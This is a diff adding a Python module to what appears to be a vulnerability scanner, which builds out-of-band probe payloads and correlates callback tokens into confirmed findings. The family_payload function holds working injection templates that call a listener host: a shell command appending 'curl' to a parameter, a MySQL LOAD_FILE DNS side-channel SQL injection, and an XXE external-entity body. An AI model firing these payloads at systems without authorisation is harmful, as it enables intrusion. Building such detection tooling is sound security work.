@@ -1,0 +1,144 @@
+"""Out-of-band (OOB) probe payloads and deterministic callback correlation.
+
+Pairs with ``execution.oob_collaborator``. Each probe embeds a unique token in a callback
+URL pointing at our listener and injects it into a request parameter using a family-
+specific template (SSRF, OOB command execution, OOB SQLi, XXE). If the target is
+vulnerable it reaches the listener; correlating the token we *sent* (recorded as an
+``oob_probe`` observation) with the tokens the listener *received* yields a confirmed
+finding with no LLM and effectively no false positives.
+
+The functions here are pure: payload templating and token→finding correlation. Minting
+tokens, sending requests and owning the listener live in the runner / orchestrator.
+"""
+
+from __future__ import annotations
+
+from typing import Any
+from urllib.parse import parse_qsl, urlparse
+
+# Probe families and the vulnerability class each confirmed callback proves.
+FAMILY_TO_CLASS = {
+    "ssrf": "SSRF",
+    "rce": "RCE",
+    "sqli": "SQLi",
+    "xxe": "XXE",
+}
+
+CONFIRMED = "confirmed"
+
+_CONFIDENCE = {
+    "ssrf": 0.95,
+    "rce": 0.97,
+    "sqli": 0.9,
+    "xxe": 0.93,
+}
+
+# Param-name hints that make a family worth probing on a given query parameter.
+_URLISH = ("url", "uri", "link", "next", "redirect", "return", "callback", "webhook", "host", "domain", "site", "feed", "target", "dest", "proxy", "fetch", "image", "img", "load")
+_IDISH = ("id", "uid", "idx", "no", "num", "pid", "cat", "page", "order", "sort")
+
+
+def family_payload(family: str, base_value: str, callback_url: str) -> str | None:
+    """Render the injected parameter value for ``family`` embedding ``callback_url``.
+
+    ``base_value`` is the benign original value (kept as a prefix where the payload appends
+    to an existing value); ``callback_url`` is the fully-built listener URL carrying the
+    unique token.
+    """
+    host = urlparse(callback_url).netloc or callback_url
+    if family == "ssrf":
+        # The parameter itself is treated as a URL by the target.
+        return callback_url
+    if family == "rce":
+        # Append an OOB command that beacons back if shell metacharacters are honoured.
+        return f"{base_value};curl -s {callback_url};"
+    if family == "sqli":
+        # MySQL UNC-path side-channel: DNS/HTTP-adjacent egress on a vulnerable stacked query.
+        return f"{base_value}' AND LOAD_FILE(CONCAT('\\\\\\\\',(SELECT 1),'.{host}\\\\a'))-- -"
+    if family == "xxe":
+        # External-entity body; used when the request carries an XML content-type.
+        return (
+            f'<?xml version="1.0"?>'
+            f'<!DOCTYPE r [<!ENTITY x SYSTEM "{callback_url}">]>'
+            f"<r>&x;</r>"
+        )
+    return None
+
+
+def _families_for_param(name: str) -> list[str]:
+    lowered = name.lower()
+    families: list[str] = []
+    if any(tok in lowered for tok in _URLISH):
+        families.append("ssrf")
+    families.append("rce")  # command injection can hide behind almost any parameter
+    if lowered in {"id", "uid", "idx", "no", "num"} or lowered.endswith("_id") or any(tok in lowered for tok in _IDISH):
+        families.append("sqli")
+    # De-dupe while preserving priority order.
+    seen: set[str] = set()
+    ordered: list[str] = []
+    for fam in families:
+        if fam not in seen:
+            seen.add(fam)
+            ordered.append(fam)
+    return ordered
+
+
+def oob_probe_params(endpoint: str) -> dict[str, Any] | None:
+    """Build ``oob_probe`` step params for the first query parameter of ``endpoint``.
+
+    Returns ``None`` if the endpoint has no query parameters. The listener base URL and
+    per-family tokens are injected/minted at execution time (the planner does not know the
+    listener address), so this only fixes the *where* (param/location) and *which families*.
+    """
+    parsed = urlparse(endpoint)
+    params = parse_qsl(parsed.query, keep_blank_values=True)
+    if not params:
+        return None
+    name, value = params[0]
+    families = _families_for_param(name)
+    if not families:
+        return None
+    return {
+        "method": "GET",
+        "url": f"{parsed.scheme}://{parsed.netloc}{parsed.path}",
+        "param": name,
+        "location": "query",
+        "baseline_value": value or "1",
+        "families": families,
+    }
+
+
+def build_oob_findings(probes: list[dict[str, Any]], received_tokens: set[str]) -> list[dict[str, Any]]:
+    """Correlate sent ``oob_probe`` observations against received callback tokens.
+
+    ``probes`` are observation dicts (``type == "oob_probe"``) each carrying ``token``,
+    ``family`` and ``param``. Every probe whose token appeared in a callback becomes a
+    confirmed finding for the family's vulnerability class. One finding per class (the
+    highest-confidence witness), in the shape ``core.confirmation`` consumes.
+    """
+    best: dict[str, dict[str, Any]] = {}
+    for probe in probes:
+        token = str(probe.get("token", ""))
+        family = str(probe.get("family", ""))
+        if not token or token not in received_tokens:
+            continue
+        vuln_class = FAMILY_TO_CLASS.get(family)
+        if not vuln_class:
+            continue
+        param = str(probe.get("param", ""))
+        confidence = _CONFIDENCE.get(family, 0.9)
+        current = best.get(vuln_class)
+        if current is not None and current["confidence"] >= confidence:
+            continue
+        best[vuln_class] = {
+            "vuln_class": vuln_class,
+            "status": CONFIRMED,
+            "confidence": confidence,
+            "rationale": (
+                f"Out-of-band callback received for the {family.upper()} probe on parameter "
+                f"'{param}', proving the target reached an attacker-controlled host."
+            ),
+            "signals": [f"oob_callback:{family}", f"param:{param}"],
+            "source": "oob",
+        }
+    return list(best.values())
